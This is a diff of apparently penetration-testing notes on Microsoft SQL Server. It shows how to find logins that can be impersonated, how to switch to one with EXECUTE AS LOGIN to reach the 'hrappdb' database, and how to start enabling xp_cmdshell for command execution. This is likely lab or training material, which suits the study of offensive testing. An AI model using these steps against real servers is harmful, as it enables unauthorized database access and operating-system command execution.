@@ -43,7 +43,7 @@ Backgroup
 
 >ERROR: Line 1: The server principal "HAERO\discovery" is not able to access the database "hrappdb" under the current security context.
 
-Solution
+Solution - find user which we can impersonate
 ```
 SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE'
 name             
@@ -53,6 +53,7 @@ hrappdb-reader
 SQL (HAERO\discovery  guest@master)> EXECUTE AS LOGIN = 'hrappdb-reader'
 SQL (hrappdb-reader  guest@master)> use hrappdb
 ```
+>Note: It's recommended to run EXECUTE AS LOGIN within the master DB, because all users, by default, have access to that database. If a user you are trying to impersonate doesn't have access to the DB you are connecting to it will present an error. Try to move to the master DB using USE master.
 ### Enable command execution
 ```
 enable_xp_cmdshell;
